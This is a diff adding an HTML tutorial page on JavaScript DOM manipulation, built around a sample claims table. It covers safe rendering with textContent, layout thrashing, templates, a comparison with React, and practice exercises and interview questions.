+  { id: 1003, patient: &#39;Sunita Shah&#39;, hospital: &#39;Lifeline&#39;,    amount: 30000,  approved: 30000,  status: &#39;Approved&#39; },
+  { id: 1004, patient: &#39;Sunita Shah&#39;, hospital: &#39;City Care&#39;,   amount: 85000,  approved: 0,      status: &#39;Rejected&#39; },
+  { id: 1005, patient: &#39;Arjun Mehta&#39;, hospital: &#39;Apollo Plus&#39;, amount: 250000, approved: 230000, status: &#39;Settled&#39; },
+  { id: 1006, patient: &#39;Arjun Mehta&#39;, hospital: &#39;Apollo Plus&#39;, amount: 60000,  approved: 60000,  status: &#39;Settled&#39; },
+  { id: 1007, patient: &#39;Kavya Nair&#39;,  hospital: &#39;City Care&#39;,   amount: 15000,  approved: null,   status: &#39;Pending&#39; },
+];
+
+const inr = new Intl.NumberFormat(&#39;en-IN&#39;, { style: &#39;currency&#39;, currency: &#39;INR&#39; });
+
+function cell(text, className) {
+  const td = document.createElement(&#39;td&#39;);
+  td.textContent = text;                         // safe for any patient name
+  if (className) td.className = className;
+  return td;
+}
+
+function renderRow(c) {
+  const tr = document.createElement(&#39;tr&#39;);
+  tr.dataset.id = c.id;
+  tr.classList.add(`status-${c.status.toLowerCase()}`);
+  tr.append(
+    cell(c.id),
+    cell(c.patient),
+    cell(c.hospital),
+    cell(inr.format(c.amount), &#39;num&#39;),
+    cell(c.approved === null ? &#39;-&#39; : inr.format(c.approved), &#39;num&#39;),   // 0 must show ₹0.00
+    cell(c.status),
+  );
+  return tr;
+}
+
+function renderClaims(list) {
+  document.querySelector(&#39;#claims tbody&#39;).replaceChildren(...list.map(renderRow));
+  const total = list.reduce((sum, c) =&gt; sum + c.amount, 0);
+  document.querySelector(&#39;#total&#39;).textContent = inr.format(total);
+}
+
+renderClaims(claims);                            // total cell → ₹6,05,000.00
+renderClaims(claims.filter(c =&gt; c.status === &#39;Pending&#39;));   // total cell → ₹1,35,000.00
+</code></pre>
+<p>Note <code>c.approved === null</code> rather than <code>c.approved ? ... : &#39;-&#39;</code>: claim 1004 has <code>approved: 0</code>, which is falsy but a real value.</p>
+<h2>11. Reflow, Repaint and Layout Thrashing</h2>
+<table>
+<thead>
+<tr>
+<th>Step</th>
+<th>Triggered by</th>
+<th>Cost</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Style</strong> recalculation</td>
+<td>Class/style changes</td>
+<td>Low to medium</td>
+</tr>
+<tr>
+<td><strong>Layout</strong> (reflow): sizes and positions</td>
+<td>Changing geometry (width, font size, adding nodes), or <strong>reading</strong> geometry after a change</td>
+<td>High; can affect the whole page</td>
+</tr>
+<tr>
+<td><strong>Paint</strong></td>
+<td>Colours, shadows, visibility</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td><strong>Composite</strong></td>
+<td><code>transform</code>, <code>opacity</code> (on their own layer)</td>
+<td>Cheap; best for animation</td>
+</tr>
+</tbody></table>
+<p>The browser batches writes and lays out once per frame, <strong>unless you read a layout value</strong> (<code>offsetHeight</code>, <code>getBoundingClientRect()</code>, <code>scrollTop</code>, <code>clientWidth</code>, <code>getComputedStyle</code>, <code>innerText</code>) after writing. Then it must lay out synchronously (&quot;forced synchronous layout&quot;).</p>
+<pre><code class="language-js">// Layout thrashing: write, read, write, read... N forced layouts
+const rows = document.querySelectorAll(&#39;#claims tbody tr&#39;);
+rows.forEach(row =&gt; {
+  row.style.height = `${row.offsetHeight + 10}px`;    // read after previous write → reflow each time
+});
+
+// Fixed: read all first, then write all (1 layout)
+const heights = [...rows].map(row =&gt; row.offsetHeight);   // reads
+rows.forEach((row, i) =&gt; { row.style.height = `${heights[i] + 10}px`; });   // writes
+</code></pre>
+<ul>
+<li>Batch DOM writes; read layout before writing, or read inside <code>requestAnimationFrame</code> (see The Event Loop).</li>
+<li>Animate <code>transform</code> and <code>opacity</code>, not <code>top</code>/<code>left</code>/<code>width</code>.</li>
+<li>For very long lists (thousands of rows), render only what is visible (virtualisation) or use CSS <code>content-visibility: auto</code>.</li>
+<li>DevTools Performance panel marks forced reflows with a purple &quot;Layout&quot; bar and a warning.</li>
+</ul>
+<h2>12. The <code>&lt;template&gt;</code> Element</h2>
+<p><code>&lt;template&gt;</code> holds inert HTML: it is parsed but not rendered, scripts do not run and images do not load until you clone it. Good for repeated markup without building every node by hand.</p>
+<pre><code class="language-html">&lt;template id=&quot;claim-row&quot;&gt;
+  &lt;tr&gt;
+    &lt;td class=&quot;id&quot;&gt;&lt;/td&gt;
+    &lt;td class=&quot;patient&quot;&gt;&lt;/td&gt;
+    &lt;td class=&quot;amount num&quot;&gt;&lt;/td&gt;
+    &lt;td&gt;&lt;span class=&quot;badge&quot;&gt;&lt;/span&gt;&lt;/td&gt;
+  &lt;/tr&gt;
+&lt;/template&gt;
+</code></pre>
+<pre><code class="language-js">const tpl = document.querySelector(&#39;#claim-row&#39;);
+
+function renderRowFromTemplate(c) {
+  const frag = tpl.content.cloneNode(true);          // DocumentFragment copy
+  const tr = frag.querySelector(&#39;tr&#39;);
+  tr.dataset.id = c.id;
+  tr.querySelector(&#39;.id&#39;).textContent = c.id;
+  tr.querySelector(&#39;.patient&#39;).textContent = c.patient;   // still textContent: safe
+  tr.querySelector(&#39;.amount&#39;).textContent = inr.format(c.amount);
+  const badge = tr.querySelector(&#39;.badge&#39;);
+  badge.textContent = c.status;
+  badge.classList.add(`badge-${c.status.toLowerCase()}`);
+  return tr;
+}
+
+document.querySelector(&#39;#claims tbody&#39;).replaceChildren(...claims.map(renderRowFromTemplate));
+</code></pre>
+<p><code>&lt;template&gt;</code> is also the basis of Web Components (custom elements with Shadow DOM).</p>
+<h2>13. Comparison with React&#39;s Virtual DOM</h2>
+<table>
+<thead>
+<tr>
+<th>Topic</th>
+<th>Direct DOM (this page)</th>
+<th>React</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Style</td>
+<td><strong>Imperative</strong>: &quot;create a td, set its text, append it&quot;</td>
+<td><strong>Declarative</strong>: &quot;the UI for this state is...&quot;</td>
+</tr>
+<tr>
+<td>Updates</td>
+<td>You find and patch the right nodes</td>
+<td>Re-render components; React diffs the new element tree against the previous one and applies minimal DOM changes</td>
+</tr>
+<tr>
+<td>Keeping UI in sync with data</td>
+<td>Your responsibility (easy to forget a spot)</td>
+<td>Automatic from state</td>
+</tr>
+<tr>
+<td>XSS</td>
+<td>Safe only if you use <code>textContent</code></td>
+<td>Text in JSX is escaped by default; <code>dangerouslySetInnerHTML</code> is the opt-out</td>
+</tr>
+<tr>
+<td>Batching</td>
+<td>Manual (fragments, read/write separation)</td>
+<td>Automatic batching of state updates</td>
+</tr>
+<tr>
+<td>Overhead</td>
+<td>None beyond what you write</td>
+<td>Library size plus diffing work</td>
+</tr>
+<tr>
+<td>Lists</td>
+<td>Rebuild or patch rows yourself</td>
+<td><code>key</code> props let React match rows</td>
+</tr>
+</tbody></table>
+<p>&quot;Virtual DOM&quot; is not faster than well-written direct DOM code; it makes <strong>correct</strong> updates easy at a reasonable cost. Knowing the real DOM still matters in React for refs, focus management, measuring layout and integrating non-React libraries. Rendering claims with React is covered in the React section; a full vanilla app is in Building a Vanilla JS App.</p>
+<p><strong>Coming from C#:</strong> The DOM is like a WPF/WinForms control tree (<code>Controls.Add</code>, <code>FindName</code>), with CSS selectors in place of names. React&#39;s model is closer to XAML data binding: describe the UI from state and let the framework update controls.</p>
+<h2>14. Practice</h2>
+<p><strong>1. Highlight all rejected claims and count them.</strong></p>
+<pre><code class="language-js">// Solution
+const rejected = document.querySelectorAll(&#39;#claims tr.status-rejected&#39;);
+rejected.forEach(tr =&gt; tr.classList.add(&#39;highlight&#39;));
+console.log(rejected.length);   // → 1 with the sample data
+</code></pre>
+<p><strong>2. Add a &quot;Remove&quot; button to each row that removes only that row.</strong></p>
+<pre><code class="language-js">// Solution (event delegation; one listener)
+document.querySelectorAll(&#39;#claims tbody tr&#39;).forEach(tr =&gt; {
+  const btn = document.createElement(&#39;button&#39;);
+  btn.type = &#39;button&#39;;
+  btn.textContent = &#39;Remove&#39;;
+  btn.className = &#39;remove&#39;;
+  const td = document.createElement(&#39;td&#39;);
+  td.append(btn);
+  tr.append(td);
+});
+document.querySelector(&#39;#claims tbody&#39;).addEventListener(&#39;click&#39;, e =&gt; {
+  e.target.closest(&#39;button.remove&#39;)?.closest(&#39;tr&#39;).remove();
+});
+</code></pre>
+<p><strong>3. Render a list of patient names safely, even if a name contains HTML.</strong></p>
+<pre><code class="language-js">// Solution
+const ul = document.querySelector(&#39;#patients&#39;);
+const names = [...new Set(claims.map(c =&gt; c.patient))];
+ul.replaceChildren(...names.map(n =&gt; Object.assign(document.createElement(&#39;li&#39;), { textContent: n })));
+// 4 items: Ravi Kumar, Sunita Shah, Arjun Mehta, Kavya Nair
+</code></pre>
+<p><strong>4. Fix the layout thrashing.</strong></p>
+<pre><code class="language-js">items.forEach(el =&gt; { el.style.width = el.parentElement.clientWidth / 2 + &#39;px&#39;; });
+</code></pre>
+<pre><code class="language-js">// Solution: read everything first, then write
+const widths = items.map(el =&gt; el.parentElement.clientWidth);
+items.forEach((el, i) =&gt; { el.style.width = `${widths[i] / 2}px`; });
+</code></pre>
+<p><strong>5. Update the status cell of claim 1002 to &quot;Approved&quot; without re-rendering the table.</strong></p>
+<pre><code class="language-js">// Solution
+const tr = document.querySelector(&#39;#claims tr[data-id=&quot;1002&quot;]&#39;);
+tr.lastElementChild.textContent = &#39;Approved&#39;;
+tr.classList.replace(&#39;status-pending&#39;, &#39;status-approved&#39;);
+</code></pre>
+<h2>15. Important Points, Cheat Sheet, Checklist and Interview Questions</h2>
+<p><strong>Important points</strong></p>
+<ul>
+<li>The DOM is a live tree of node objects built from HTML; changing it changes the page.</li>
+<li><code>querySelector(All)</code> take any CSS selector; <code>querySelectorAll</code> is static, <code>getElementsBy*</code>, <code>children</code> and <code>childNodes</code> are live.</li>
+<li>Create with <code>createElement</code>, insert with <code>append</code>/<code>prepend</code>/<code>before</code>/<code>after</code>/<code>replaceChildren</code>; inserting an existing node moves it.</li>
+<li><code>textContent</code> for data, always; <code>innerHTML</code> with untrusted data is an XSS hole (<code>onerror</code> attributes run).</li>
+<li>Attributes are the HTML&#39;s initial strings; properties are the current, typed state (<code>value</code>, <code>checked</code>, <code>disabled</code>).</li>
+<li><code>dataset</code> maps <code>data-*</code> attributes (strings, camelCase); <code>classList</code> manages classes.</li>
+<li>Use element-only traversal (<code>parentElement</code>, <code>children</code>, <code>closest</code>) to skip whitespace text nodes.</li>
+<li>Batch insertions (fragment, <code>replaceChildren(...nodes)</code>), and separate layout reads from writes to avoid thrashing.</li>
+<li><code>&lt;template&gt;</code> holds inert markup to clone; still fill it with <code>textContent</code>.</li>
+<li>React&#39;s virtual DOM trades some overhead for declarative, automatically correct updates.</li>
+</ul>
+<p><strong>Cheat sheet</strong></p>
+<pre><code class="language-js">const el = document.querySelector(&#39;#claims tbody&#39;);
+const all = [...document.querySelectorAll(&#39;tr[data-id]&#39;)];
+
+const tr = document.createElement(&#39;tr&#39;);
+tr.dataset.id = 1002;                       // data-id=&quot;1002&quot;
+tr.classList.add(&#39;status-pending&#39;);
+tr.append(Object.assign(document.createElement(&#39;td&#39;), { textContent: &#39;Ravi Kumar&#39; }));
+el.append(tr);                              // also: prepend, before, after
+el.replaceChildren(...rows);                // replace all / clear with no args
+tr.replaceWith(newTr); tr.remove();
+
+el.textContent = userInput;                 // safe
+el.innerHTML = trustedMarkupOnly;           // XSS risk with data
+input.value; input.getAttribute(&#39;value&#39;);   // current vs initial
+tr.closest(&#39;table&#39;); tr.matches(&#39;.x&#39;); tr.parentElement; tr.children;
+
+const frag = document.createDocumentFragment();
+const copy = document.querySelector(&#39;#tpl&#39;).content.cloneNode(true);
+// Read layout (offsetHeight, getBoundingClientRect) before writes, not between
+</code></pre>
+<p><strong>Checklist</strong></p>
+<ul>
+<li><input disabled="" type="checkbox"> Sketch the DOM tree for a small HTML snippet</li>
+<li><input disabled="" type="checkbox"> Choose between <code>getElementById</code>, <code>querySelector</code> and <code>querySelectorAll</code></li>
+<li><input disabled="" type="checkbox"> Explain and fix the live-collection loop bug</li>
+<li><input disabled="" type="checkbox"> Create, insert, move and clone elements</li>
+<li><input disabled="" type="checkbox"> Explain <code>textContent</code> vs <code>innerText</code> vs <code>innerHTML</code> and demonstrate the XSS risk</li>
+<li><input disabled="" type="checkbox"> Explain attribute vs property with <code>input.value</code> and <code>disabled</code></li>
+<li><input disabled="" type="checkbox"> Use <code>dataset</code>, <code>classList</code> and <code>closest</code></li>
+<li><input disabled="" type="checkbox"> Render the claims array into a table with a formatted total</li>
+<li><input disabled="" type="checkbox"> Spot and fix layout thrashing</li>
+<li><input disabled="" type="checkbox"> Use a <code>&lt;template&gt;</code> to render rows</li>
+</ul>
+<p><strong>Interview questions (short answers)</strong></p>
+<ol>
+<li><strong>What is the DOM?</strong> A tree of objects representing the document that scripts can read and modify; the browser renders from it.</li>
+<li><strong><code>querySelectorAll</code> vs <code>getElementsByClassName</code>?</strong> The first returns a static <code>NodeList</code> for any CSS selector; the second a live <code>HTMLCollection</code> for one class.</li>
+<li><strong>What is a live collection?</strong> One that updates automatically as the DOM changes, which can break index-based loops.</li>
+<li><strong><code>textContent</code> vs <code>innerText</code>?</strong> <code>textContent</code> returns all text cheaply; <code>innerText</code> returns rendered text only and triggers layout.</li>
+<li><strong>Why is <code>innerHTML</code> dangerous?</strong> It parses strings as HTML, so untrusted data can inject elements with event handlers (XSS).</li>
+<li><strong>Attribute vs property?</strong> Attributes are HTML strings (initial values); properties are live, typed fields on the DOM object.</li>
+<li><strong>How do you read <code>data-claim-id</code>?</strong> <code>el.dataset.claimId</code> (a string).</li>
+<li><strong>What does <code>closest()</code> do?</strong> Returns the nearest ancestor (including itself) matching a selector, or <code>null</code>.</li>
+<li><strong><code>append</code> vs <code>appendChild</code>?</strong> <code>append</code> takes multiple nodes and strings and returns nothing; <code>appendChild</code> takes one node and returns it.</li>
+<li><strong>What is a DocumentFragment?</strong> An off-document container for building nodes and inserting them in one operation.</li>
+<li><strong>What is layout thrashing?</strong> Interleaving DOM writes and layout reads, forcing a synchronous reflow on each read.</li>
+<li><strong>Which properties are cheap to animate?</strong> <code>transform</code> and <code>opacity</code>; they can be handled by the compositor without layout.</li>
+<li><strong>What is the <code>&lt;template&gt;</code> element?</strong> Inert, unrendered markup that you clone with <code>content.cloneNode(true)</code>.</li>
+<li><strong>Is the virtual DOM faster than the real DOM?</strong> Not inherently; it makes correct, declarative updates easy by diffing and applying minimal changes.</li>
+<li><strong>What happens when you append a node that is already in the document?</strong> It is moved, not copied.</li>
+</ol>
+</article>
+          <p class="credit-line">Notes generated using Claude (Anthropic), for revision · <a href="../../credits/">Credits</a></p>
+          <nav class="pager"><a class="prev" href="../../javascript/error-handling/"><small>← Previous</small>Error Handling</a>
+          <a class="next" href="../../javascript/events-in-depth/"><small>Next →</small>Events in Depth</a></nav></div></main>
+      <footer class="site-footer">Made with <span class="heart" aria-label="love">♥</span> by <strong>Rohit R</strong><span class="footer-sep">·</span><a href="../../credits/">Credits</a><span class="footer-sep">·</span><a href="https://github.com/rohit-rambade/exec-recall" target="_blank" rel="noopener">Contribute on GitHub</a></footer>
+    </div>
+    <aside class="toc" id="toc"></aside>
+  </div>
+  <div class="scrim" id="scrim"></div>
+
+  <div class="search-modal" id="searchModal" hidden>
+    <div class="search-box">
+      <div class="search-input-row">
+        <svg viewBox="0 0 24 24" width="18" height="18"><circle cx="11" cy="11" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path d="m20 20-3.5-3.5" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+        <input id="searchInput" type="search" placeholder="Search topics, headings and content…" autocomplete="off">
+        <kbd>Esc</kbd>
+      </div>
+      <div class="search-results" id="searchResults"></div>
+    </div>
+  </div>
+
+  <button class="to-top" id="toTop" aria-label="Back to top">↑</button>
+
+  <script src="../../assets/vendor/marked.min.js"></script>
+  <script src="../../assets/vendor/highlight.min.js"></script>
+  <script src="../../site-data.js"></script>
+  <script src="../../assets/app.js"></script>
+</body>
+</html>
